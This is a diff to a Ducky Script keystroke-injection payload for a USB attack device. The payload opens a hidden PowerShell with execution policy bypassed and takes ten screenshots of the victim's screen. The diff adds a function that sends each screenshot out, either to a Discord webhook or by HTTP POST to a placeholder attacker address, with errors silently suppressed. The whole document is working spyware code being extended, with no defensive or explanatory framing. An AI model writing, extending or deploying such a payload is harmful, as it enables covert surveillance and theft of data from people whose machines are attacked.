@@ -3,11 +3,20 @@ DELAY 1800
 GUI r
 DELAY 700
 STRING powershell -w hidden -nop -ep bypass -c "Add-Type -AssemblyName
-STRING  System.Windows.Forms|Out-Null;for($i=1;$i -le
+STRING  System.Windows.Forms|Out-Null;$sg=@{s='#SINK#';w='#WEBHOOK#';u='http://#IP#:#PORT#/up'};functi
+STRING on
+STRING  UD($f){if(!(Test-Path $f)){return};if($sg.s -eq
+STRING  'discord'){$b='----bd'+[guid]::NewGuid().ToString('N');$e=[Text.Encoding]::GetEncoding('iso-88
+STRING 59-1');$n=[IO.Path]::GetFileName($f);$y=[IO.File]::ReadAllBytes($f);$h="--$b`r`nContent-Disposi
+STRING tion:
+STRING  form-data; name=`"files[0]`"; filename=`"$n`"`r`nContent-Type:
+STRING  application/octet-stream`r`n`r`n";$t="`r`n--$b--`r`n";$w=New-Object
+STRING  Net.WebClient;$w.Headers.Add('Content-Type',"multipart/form-data;
+STRING  boundary=$b");try{$w.UploadData($sg.w,'POST',$e.GetBytes($h)+$y+$e.GetBytes($t))|Out-Null}catc
+STRING h{}}else{try{(New-Object
+STRING  Net.WebClient).UploadFile($sg.u,'POST',$f)|Out-Null}catch{}}};;for($i=1;$i -le
 STRING  10;$i++){$b=[Windows.Forms.Screen]::PrimaryScreen.Bounds;$bmp=New-Object Drawing.Bitmap
 STRING  $b.Width,$b.Height;$g=[Drawing.Graphics]::FromImage($bmp);$g.CopyFromScreen($b.Location,[Drawi
-STRING ng.Point]::Empty,$b.Size);$f=$env:TEMP+'\s'+$i+'.png';$bmp.Save($f);$w=New-Object
-STRING  Net.WebClient;$w.UploadFile('http://#IP#:#PORT#/up','POST',$f)|Out-Null;$bmp.Dispose();$g.Disp
-STRING ose();Start-Sleep
-STRING  5}"
+STRING ng.Point]::Empty,$b.Size);$f=$env:TEMP+'\s'+$i+'.png';$bmp.Save($f);UD
+STRING  $f;$bmp.Dispose();$g.Dispose();Start-Sleep 5}"
 ENTER
